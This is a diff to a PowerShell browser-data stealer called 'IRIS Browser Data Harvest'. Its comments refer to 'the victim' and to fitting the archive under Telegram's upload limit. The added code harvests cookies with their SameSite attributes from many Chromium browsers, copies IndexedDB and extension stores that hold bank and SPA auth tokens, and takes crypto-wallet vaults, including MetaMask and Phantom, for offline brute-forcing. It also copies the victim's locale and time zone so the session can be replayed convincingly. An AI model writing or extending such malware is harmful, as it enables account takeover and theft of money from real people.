@@ -185,11 +185,16 @@ function Write-CookieFiles {
     $prefix = if ($isHttpOnly) { "#HttpOnly_" } else { "" }
     [void]$netscape.AppendLine("$prefix$hostName`t$include`t$path`t$secureText`t$expires`t$name`t$value")
 
+    # Chrome stores 0 = no restriction (SameSite=None), 1 = Lax,
+    # 2 = Strict and -1 = unspecified. Keeping the real value matters for
+    # Google's __Secure-3PSIDTS/__Secure-3PSIDCC cookies, which are
+    # SameSite=None and are dropped from cross-site requests when mislabelled.
     $sameSite = "lax"
     if ($null -ne $c.same_site) {
-      $ss = 0
-      try { $ss = [int]$c.same_site } catch { $ss = 0 }
+      $ss = -1
+      try { $ss = [int]$c.same_site } catch { $ss = -1 }
       if ($ss -eq 2) { $sameSite = "strict" }
+      elseif ($ss -eq 0) { $sameSite = "none" }
     }
 
     $item = [ordered]@{
@@ -604,6 +609,39 @@ function Get-DirSize {
   } catch { return 0 }
 }
 
+# IndexedDB / Service Worker / extension storage are per-origin LevelDB
+# folders. Copy whole origin folders newest-first under a byte cap so each
+# database stays internally consistent (a partial LevelDB is unreadable).
+function Copy-OriginStores {
+  param(
+    [string]$Source,
+    [string]$DestinationDir,
+    [long]$MaxBytes,
+    [long]$Budget
+  )
+  $result = [ordered]@{ bytes = [int64]0; dirs = 0 }
+  if (-not (Test-Path -LiteralPath $Source)) { return $result }
+  $limit = [math]::Min($MaxBytes, $Budget)
+  if ($limit -le 0) { return $result }
+  $dest = Join-Path $DestinationDir (Split-Path -Leaf $Source)
+  New-Item -ItemType Directory -Force -Path $dest | Out-Null
+  $originDirs = @(Get-ChildItem -LiteralPath $Source -Directory -ErrorAction SilentlyContinue |
+    Sort-Object LastWriteTime -Descending)
+  foreach ($od in $originDirs) {
+    $size = Get-DirSize $od.FullName
+    if ($size -le 0) { continue }
+    if (($result.bytes + $size) -gt $limit) { continue }
+    $target = Join-Path $dest $od.Name
+    try {
+      New-Item -ItemType Directory -Force -Path $target | Out-Null
+      Copy-Item -Path (Join-Path $od.FullName '*') -Destination $target -Recurse -Force
+      $result.bytes += $size
+      $result.dirs++
+    } catch { }
+  }
+  return $result
+}
+
 function ConvertFrom-AbeBlob {
   param([byte[]]$Blob, [string]$KeyHex)
   if (-not $Blob -or $Blob.Length -lt 31 -or [string]::IsNullOrEmpty($KeyHex)) { return $null }
@@ -769,6 +807,75 @@ if ($abeKeys.Count -gt 0) {
 # Convert ChromElevator output -> Netscape + IRIS JSON
 # ---------------------------------------------------------------------------
 
+# Source user-data roots, needed here to read the real SameSite values for
+# ChromElevator's output. The same map is defined again below for the data
+# export section.
+$chromiumRoots = @{
+  "Chrome"          = (Join-Path $env:LOCALAPPDATA "Google\Chrome\User Data")
+  "Chrome Beta"     = (Join-Path $env:LOCALAPPDATA "Google\Chrome Beta\User Data")
+  "Chrome Dev"      = (Join-Path $env:LOCALAPPDATA "Google\Chrome Dev\User Data")
+  "Chrome Canary"   = (Join-Path $env:LOCALAPPDATA "Google\Chrome SxS\User Data")
+  "Chromium"        = (Join-Path $env:LOCALAPPDATA "Chromium\User Data")
+  "Edge"            = (Join-Path $env:LOCALAPPDATA "Microsoft\Edge\User Data")
+  "Edge Beta"       = (Join-Path $env:LOCALAPPDATA "Microsoft\Edge Beta\User Data")
+  "Edge Dev"        = (Join-Path $env:LOCALAPPDATA "Microsoft\Edge Dev\User Data")
+  "Edge Canary"     = (Join-Path $env:LOCALAPPDATA "Microsoft\Edge SxS\User Data")
+  "Brave"           = (Join-Path $env:LOCALAPPDATA "BraveSoftware\Brave-Browser\User Data")
+  "Brave Beta"      = (Join-Path $env:LOCALAPPDATA "BraveSoftware\Brave-Browser-Beta\User Data")
+  "Brave Nightly"   = (Join-Path $env:LOCALAPPDATA "BraveSoftware\Brave-Browser-Nightly\User Data")
+  "Avast"           = (Join-Path $env:LOCALAPPDATA "AVAST Software\Browser\User Data")
+  "AVG"             = (Join-Path $env:LOCALAPPDATA "AVG\AVG Browser\User Data")
+  "Vivaldi"         = (Join-Path $env:LOCALAPPDATA "Vivaldi\User Data")
+  "Yandex"          = (Join-Path $env:LOCALAPPDATA "Yandex\YandexBrowser\User Data")
+  "Thorium"         = (Join-Path $env:LOCALAPPDATA "Thorium\User Data")
+  "SRWare Iron"     = (Join-Path $env:LOCALAPPDATA "SRWare Iron\User Data")
+  "Comodo Dragon"   = (Join-Path $env:LOCALAPPDATA "Comodo\Dragon\User Data")
+  "Slimjet"         = (Join-Path $env:LOCALAPPDATA "Slimjet\User Data")
+  "360 Browser"     = (Join-Path $env:LOCALAPPDATA "360Chrome\Chrome\User Data")
+  "Arc"             = (Join-Path $env:LOCALAPPDATA "Arc\User Data")
+  "Whale"           = (Join-Path $env:LOCALAPPDATA "Naver\Naver Whale\User Data")
+}
+
+# ChromElevator's JSON omits same_site. Read the plaintext samesite column
+# from the source DB and attach it so Google's __Secure-3P* cookies stay
+# SameSite=None instead of being downgraded to Lax (which drops them on
+# cross-site requests such as accounts.google.com frames).
+function Get-ChromiumSamesiteMap {
+  param([string]$SrcProfile)
+  $map = @{}
+  if (-not $SrcProfile -or -not (Test-Path -LiteralPath $SrcProfile)) { return $map }
+  $dbSrc = Join-Path $SrcProfile "Network\Cookies"
+  if (-not (Test-Path -LiteralPath $dbSrc)) { $dbSrc = Join-Path $SrcProfile "Cookies" }
+  if (-not (Test-Path -LiteralPath $dbSrc)) { return $map }
+  $sql = "SELECT host_key, name, path, samesite FROM cookies"
+  $rows = @()
+  try { $rows = @(Invoke-SqliteRows -DbPath $dbSrc -Sql $sql) } catch { $rows = @() }
+  if ($rows.Count -eq 0) {
+    try {
+      $db = Copy-DbForRead $dbSrc
+      $rows = @(Invoke-SqliteRowsSafe -DbPath $db -Sql $sql)
+      Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
+    } catch { $rows = @() }
+  }
+  foreach ($r in $rows) {
+    $map[("{0}|{1}|{2}" -f $r.host_key, $r.name, $r.path)] = $r.samesite
+  }
+  return $map
+}
+
+function Add-ChromiumSamesite {
+  param($Cookies, [hashtable]$Map)
+  if (-not $Map -or $Map.Count -eq 0) { return $Cookies }
+  foreach ($c in @($Cookies)) {
+    if ($null -ne $c.same_site) { continue }
+    $key = "{0}|{1}|{2}" -f $c.host, $c.name, $c.path
+    if ($Map.ContainsKey($key)) {
+      Add-Member -InputObject $c -NotePropertyName same_site -NotePropertyValue $Map[$key] -Force
+    }
+  }
+  return $Cookies
+}
+
 $summary = New-Object System.Collections.Generic.List[object]
 $totalCookies = 0
 
@@ -791,6 +898,13 @@ if (Test-Path -LiteralPath $rawDir) {
         continue
       }
 
+      # Attach the real SameSite values from the source database.
+      $srcRoot = $chromiumRoots[$browser]
+      if ($srcRoot) {
+        $srcProfile = Join-Path $srcRoot $profile
+        $cookies = Add-ChromiumSamesite -Cookies $cookies -Map (Get-ChromiumSamesiteMap $srcProfile)
+      }
+
       $dest = Join-Path (Join-Path $stageDir $browser) $profile
       New-Item -ItemType Directory -Force -Path $dest | Out-Null
       $count = Write-CookieFiles -Dir $dest -Cookies $cookies -Browser $browser -Profile $profile -ExpiryUnit chrome
@@ -804,11 +918,17 @@ if (Test-Path -LiteralPath $rawDir) {
         }
       }
 
+      # Chrome 146+ binds Google sign-ins to the device (DBSC). A bound
+      # session is refused on another machine; record it so IRIS can warn.
+      $bound = @($cookies | Where-Object {
+        [string]$_.name -match '^__Secure-[13]PSIDRTS$' -and [string]$_.host -match 'google\.com$'
+      }).Count -gt 0
       $summary.Add([ordered]@{
         browser = $browser
         profile = $profile
         cookies = $count
         folder  = "$browser/$profile"
+        boundSession = $bound
       }) | Out-Null
       $totalCookies += $count
       Write-Log ("  {0}/{1}: {2} cookies" -f $browser, $profile, $count)
@@ -857,7 +977,14 @@ $flatChromiumRoots = @{
 # Extension payloads dominate the archive. Keep each under the cap and stop
 # once the running total is reached, so the zip stays within Telegram's limit.
 $extPerLimit = 8MB
-$extTotalLimit = 25MB
+$extTotalLimit = 12MB
+
+# Session stores (IndexedDB, extension storage, service-worker DB) carry auth
+# tokens for SPAs and banks. Keep the whole harvest under Telegram's 50 MB
+# document limit, so these pools are shared across every profile. Wallets get
+# their own pool because their vault is the highest-value data.
+$sessionStoreBudget = 8MB
+$walletStorageBudget = 18MB
 
 function Set-ProfileStat {
   param([string]$Folder, [string]$Name, $Value)
@@ -922,7 +1049,7 @@ function Read-ChromiumCookies {
   if (-not (Test-Path -LiteralPath $dbSrc)) { return @() }
 
   $sql = @"
-SELECT host_key, name, value, encrypted_value, path, expires_utc, is_secure, is_httponly FROM cookies
+SELECT host_key, name, value, encrypted_value, path, expires_utc, is_secure, is_httponly, samesite FROM cookies
 "@
   # Read the live database first; SQLite allows concurrent readers even while
   # the browser holds the file. Fall back to a snapshot copy if that fails.
@@ -963,7 +1090,7 @@ SELECT host_key, name, value, encrypted_value, path, expires_utc, is_secure, is_
         expires     = $r.expires_utc
         is_secure   = ([int64]$r.is_secure -ne 0)
         is_httponly = ([int64]$r.is_httponly -ne 0)
-        same_site   = $null
+        same_site   = $r.samesite
       }) | Out-Null
     }
     return $out
@@ -972,6 +1099,154 @@ SELECT host_key, name, value, encrypted_value, path, expires_utc, is_secure, is_
       Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
     }
   }
+}
+
+# The victim's UI language is stored in Preferences. IRIS reuses it so the
+# imported profile speaks the same language instead of drawing a random one.
+function Get-PreferredLocale {
+  param([string]$Value)
+  if (-not $Value) { return $null }
+  $first = ([string]$Value -split ",")[0].Trim()
+  if (-not $first) { return $null }
+  return $first
+}
+
+function Read-ChromiumLocale {
+  param([string]$SrcProfile)
+  $path = Join-Path $SrcProfile "Preferences"
+  if (-not (Test-Path -LiteralPath $path)) { return $null }
+  try {
+    $prefs = Get-Content -LiteralPath $path -Raw -Encoding UTF8 | ConvertFrom-Json
+    $intl = $prefs.intl
+    if (-not $intl) { return $null }
+    $languages = $null
+    foreach ($key in @("accept_languages", "selected_languages")) {
+      if ($intl.$key) { $languages = [string]$intl.$key; break }
+    }
+    $locale = Get-PreferredLocale $languages
+    if (-not $locale -and $intl.app_locale) { $locale = Get-PreferredLocale ([string]$intl.app_locale) }
+    if (-not $locale) { return $null }
+    if (-not $languages) { $languages = $locale }
+    return [ordered]@{ locale = $locale; languages = $languages }
+  } catch {
+    return $null
+  }
+}
+
+function Read-FirefoxLocale {
+  param([string]$SrcDir)
+  $path = Join-Path $SrcDir "prefs.js"
+  if (-not (Test-Path -LiteralPath $path)) { return $null }
+  try {
+    $text = Get-Content -LiteralPath $path -Raw -Encoding UTF8
+    $languages = $null
+    $locale = $null
+    $m = [regex]::Match($text, 'user_pref\("intl\.accept_languages",\s*"([^"]*)"\)')
+    if ($m.Success) { $languages = $m.Groups[1].Value }
+    $m = [regex]::Match($text, 'user_pref\("general\.useragent\.locale",\s*"([^"]*)"\)')
+    if ($m.Success) { $locale = Get-PreferredLocale $m.Groups[1].Value }
+    if (-not $locale) { $locale = Get-PreferredLocale $languages }
+    if (-not $locale) { return $null }
+    if (-not $languages) { $languages = $locale }
+    return [ordered]@{ locale = $locale; languages = $languages }
+  } catch {
+    return $null
+  }
+}
+
+function Get-UtcOffsetMinutes {
+  try {
+    return [int][TimeZoneInfo]::Local.GetUtcOffset([DateTime]::UtcNow).TotalMinutes
+  } catch {
+    return 0
+  }
+}
+
+# Crypto wallets keep the vault in chrome.storage.local / IndexedDB. Their
+# code is often 50-80 MB, so it is installed from the Web Store on import;
+# only the small vault store travels in the harvest.
+$script:WalletExtensionIds = @(
+  "nkbihfbeogaeaoehlefnkodbefgpgknn", # MetaMask
+  "bfnaelmomeimhlpmgjnjophhpkkoljpa", # Phantom
+  "acmacodkjbdgmoleebolmdjonilkdbch", # Rabby
+  "mcohilncbfahbmgdjkbpemcciiolgcge", # OKX Wallet
+  "bhhhlbepdkbapadjdnnojkbgioiodbic", # Solflare
+  "egjidjbpglichdcondbcbdnbeeppgdph", # Trust Wallet
+  "dmkamcknogkgcdfhhbddcghachkejeap", # Keplr
+  "ibnejdfjmmkpcnlpebkaeaentfehkmob", # TronLink
+  "fhbohimaelbohpjbbldcngcnapndodjp", # Binance Wallet
+  "hnlfjajlmdpcpddnpjipbfmmhjbnmbjc", # Coinbase Wallet
+  "opcgpfmicipocghbnhcekdcfmpmpgmpc"  # Slush (Sui)
+)
+
+function Test-WalletExtension {
+  param([string]$Id, [string]$Name)
+  if ($Id -and ($script:WalletExtensionIds -contains $Id)) { return $true }
+  if ($Name -and $Name -match 'MetaMask|Phantom|Coinbase|Rabby|OKX|Solflare|Trust Wallet|Keplr|TronLink|Binance|Exodus|Ledger|Trezor|Slush|Sui Wallet|Backpack|MathWallet|SafePal|Bitget|Zerion|Rainbow|Varial|Wallet') {
+    return $true
+  }
+  return $false
+}
+
+# Copy one wallet's chrome.storage.local / IndexedDB / sync store. Whole
+# LevelDB folders only, under a global wallet budget so several profiles do
+# not push the archive past Telegram's limit.
+function Copy-WalletStorage {
+  param(
+    [string]$SrcProfile,
+    [string]$DataDir,
+    [string]$Id,
+    [long]$LesCap = 11MB,
+    [long]$IdbCap = 2MB
+  )
+  $copied = New-Object System.Collections.Generic.List[string]
+  $script:walletStorageBudget = [int64]$script:walletStorageBudget
+
+  $lesSrc = Join-Path $SrcProfile "Local Extension Settings\$Id"
+  if (Test-Path -LiteralPath $lesSrc) {
+    $lesDest = Join-Path (Join-Path $DataDir "Local Extension Settings") $Id
+    if (Test-Path -LiteralPath $lesDest) {
+      $copied.Add("Local Extension Settings/$Id")
+    } else {
+      $size = Get-DirSize $lesSrc
+      if ($size -le $LesCap -and $size -le $script:walletStorageBudget) {
+        New-Item -ItemType Directory -Force -Path $lesDest | Out-Null
+        Copy-Item -Path (Join-Path $lesSrc '*') -Destination $lesDest -Recurse -Force -ErrorAction SilentlyContinue
+        $script:walletStorageBudget = [int64]$script:walletStorageBudget - [int64]$size
+        $copied.Add("Local Extension Settings/$Id")
+      }
+    }
+  }
+  foreach ($store in @("Sync Extension Settings", "Extension State")) {
+    $src = Join-Path (Join-Path $SrcProfile $store) $Id
+    if (Test-Path -LiteralPath $src) {
+      $dest = Join-Path (Join-Path $DataDir $store) $Id
+      if (-not (Test-Path -LiteralPath $dest)) {
+        New-Item -ItemType Directory -Force -Path $dest | Out-Null
+        Copy-Item -Path (Join-Path $src '*') -Destination $dest -Recurse -Force -ErrorAction SilentlyContinue
+      }
+      $copied.Add("$store/$Id")
+    }
+  }
+  $idbRoot = Join-Path $SrcProfile "IndexedDB"
+  if (Test-Path -LiteralPath $idbRoot) {
+    foreach ($idb in @(Get-ChildItem -LiteralPath $idbRoot -Directory -ErrorAction SilentlyContinue |
+      Where-Object { $_.Name -like "*$Id*" })) {
+      $idbDest = Join-Path (Join-Path $DataDir "IndexedDB") $idb.Name
+      if (Test-Path -LiteralPath $idbDest) {
+        $copied.Add("IndexedDB/$($idb.Name)")
+        continue
+      }
+      $size = Get-DirSize $idb.FullName
+      if ($size -le $IdbCap -and $size -le $script:walletStorageBudget) {
+        New-Item -ItemType Directory -Force -Path $idbDest | Out-Null
+        Copy-Item -Path (Join-Path $idb.FullName '*') -Destination $idbDest -Recurse -Force -ErrorAction SilentlyContinue
+        $script:walletStorageBudget = [int64]$script:walletStorageBudget - [int64]$size
+        $copied.Add("IndexedDB/$($idb.Name)")
+      }
+    }
+  }
+  return $copied
 }
 
 function Export-ChromiumProfileData {
@@ -986,6 +1261,7 @@ function Export-ChromiumProfileData {
   $stats = [ordered]@{
     history = 0; bookmarks = 0; downloads = 0; autofill = 0; cards = 0
     addresses = 0; extensions = 0; passwords = 0; localStorageFiles = 0
+    locale = $null; languages = $null; utcOffsetMinutes = (Get-UtcOffsetMinutes)
   }
   if (-not $SrcProfile -or -not (Test-Path -LiteralPath $SrcProfile)) {
     return $stats
@@ -1005,6 +1281,29 @@ function Export-ChromiumProfileData {
     if (Copy-DirIfExists (Join-Path $SrcProfile $name) $dataDir) {
       $stats.localStorageFiles += @(Get-ChildItem -LiteralPath (Join-Path $SrcProfile $name) -Recurse -File -ErrorAction SilentlyContinue).Count
     }
+  }
+
+  # Per-origin auth stores. Without these, SPAs and bank dashboards that keep
+  # their token in IndexedDB / extension storage ask for a fresh login even
+  # though the cookies are valid.
+  $sessionStoreBytes = [int64]0
+  $script:sessionStoreBudget = [int64]$script:sessionStoreBudget
+  foreach ($store in @(
+    @{ Name = "Local Extension Settings"; Cap = 3MB },
+    @{ Name = "IndexedDB"; Cap = 4MB },
+    @{ Name = "Service Worker"; Cap = 1MB }
+  )) {
+    $res = Copy-OriginStores -Source (Join-Path $SrcProfile $store.Name) `
+      -DestinationDir $dataDir -MaxBytes $store.Cap -Budget $script:sessionStoreBudget
+    $script:sessionStoreBudget = [int64]$script:sessionStoreBudget - [int64]$res.bytes
+    $sessionStoreBytes += [int64]$res.bytes
+  }
+  $stats.sessionStoreBytes = $sessionStoreBytes
+
+  $intl = Read-ChromiumLocale $SrcProfile
+  if ($intl) {
+    $stats.locale = $intl.locale
+    $stats.languages = $intl.languages
   }
 
   # History + downloads
@@ -1196,6 +1495,7 @@ FROM addresses
   if ($settings) {
     try {
       $list = New-Object System.Collections.Generic.List[object]
+      $wallets = New-Object System.Collections.Generic.List[object]
       $copiedBytes = [int64]0
       $extDestRoot = Join-Path $dataDir "Extensions"
       foreach ($id in @($settings.PSObject.Properties.Name)) {
@@ -1248,6 +1548,22 @@ FROM addresses
         if ($null -ne $setting.state) { $enabled = ([int]$setting.state -eq 1) }
         if ($setting.disable_reasons -and @($setting.disable_reasons).Count -gt 0) { $enabled = $false }
 
+        $isWallet = Test-WalletExtension -Id $id -Name $name
+        $walletStorage = @()
+        if ($isWallet) {
+          $walletStorage = @(Copy-WalletStorage -SrcProfile $SrcProfile -DataDir $dataDir -Id $id)
+          $wallets.Add([pscustomobject]@{
+            id      = $id
+            name    = $name
+            version = $version
+            enabled = $enabled
+            storage = $walletStorage
+            # The vault is encrypted with the wallet's own password; IRIS
+            # imports it as-is so it can be unlocked or brute-forced offline.
+            locked  = $true
+          }) | Out-Null
+        }
+
         $size = [int64](Get-DirSize $srcExtDir)
         $copied = $false
         if ($size -gt 0 -and $size -le $extPerLimit -and ($copiedBytes + $size) -le $extTotalLimit) {
@@ -1273,10 +1589,16 @@ FROM addresses
           location      = $setting.location
           size_bytes    = $size
           copied        = $copied
+          wallet        = $isWallet
+          storage       = @($walletStorage)
           relative_path = if ($copied) { "Extensions/$id/$(Split-Path -Leaf $srcExtDir)" } else { $null }
         }) | Out-Null
       }
       Write-JsonFile (Join-Path $Dest "extensions.json") $list.ToArray()
+      if ($wallets.Count -gt 0) {
+        Write-JsonFile (Join-Path $Dest "wallets.json") $wallets.ToArray()
+        Write-Log ("    Wallets: " + (($wallets | ForEach-Object { $_.name }) -join ", "))
+      }
       $stats.extensions = @($list | Where-Object { $_.enabled }).Count
     } catch {
       Write-Log "    Extension export failed: $($_.Exception.Message)"
@@ -1378,11 +1700,15 @@ function Add-NativeChromiumProfile {
     $keyHex = Get-ChromiumKeyHex $Root
     $cookies = @(Read-ChromiumCookies -SrcProfile $SrcProfile -KeyHex $keyHex)
     $count = Write-CookieFiles -Dir $dest -Cookies $cookies -Browser $Browser -Profile $Profile -ExpiryUnit chrome
+    $bound = @($cookies | Where-Object {
+      [string]$_.name -match '^__Secure-[13]PSIDRTS$' -and [string]$_.host -match 'google\.com$'
+    }).Count -gt 0
     $summary.Add([ordered]@{
       browser = $Browser
       profile = $Profile
       cookies = $count
       folder  = $folder
+      boundSession = $bound
     }) | Out-Null
     $script:totalCookies += $count
     $covered[$folder] = $true
@@ -1467,6 +1793,7 @@ foreach ($root in $ffRoots) {
         profile = $profile
         cookies = $count
         folder  = "$family/$profile"
+        boundSession = $false
       }) | Out-Null
       $totalCookies += $count
       $ffFound++
@@ -1491,13 +1818,22 @@ function Export-FirefoxProfileData {
     [string]$Dest
   )
 
-  $stats = [ordered]@{ history = 0; bookmarks = 0; downloads = 0; autofill = 0; extensions = 0; passwords = 0 }
+  $stats = [ordered]@{
+    history = 0; bookmarks = 0; downloads = 0; autofill = 0; extensions = 0; passwords = 0
+    locale = $null; languages = $null; utcOffsetMinutes = (Get-UtcOffsetMinutes)
+  }
   if (-not (Test-Path -LiteralPath $SrcDir)) { return $stats }
 
   $dataDir = Join-Path $Dest "data"
   New-Item -ItemType Directory -Force -Path $dataDir | Out-Null
   foreach ($name in @("places.sqlite", "formhistory.sqlite", "logins.json", "key4.db", "extensions.json", "prefs.js")) {
     Copy-FileIfExists (Join-Path $SrcDir $name) $dataDir | Out-Null
+  }
+
+  $intl = Read-FirefoxLocale $SrcDir
+  if ($intl) {
+    $stats.locale = $intl.locale
+    $stats.languages = $intl.languages
   }
 
   $placesSrc = Join-Path $SrcDir "places.sqlite"
@@ -1741,11 +2077,21 @@ foreach ($row in $summary) {
   }
 }
 
+$osName = "windows"
+try {
+  $osDescription = [System.Runtime.InteropServices.RuntimeInformation]::OSDescription
+  if ($osDescription -match "Darwin") { $osName = "macos" }
+  elseif ($osDescription -match "Linux") { $osName = "linux" }
+} catch {
+  if ($env:OS -ne "Windows_NT") { $osName = "linux" }
+}
+
 $manifest = [ordered]@{
   tool         = "IRIS Browser Data Harvest"
-  version      = "2.0"
+  version      = "2.1"
   hostname     = $env:COMPUTERNAME
   user         = $env:USERNAME
+  os           = $osName
   collectedAt  = (Get-Date).ToString("o")
   totals       = $totals
   browsers     = $summary
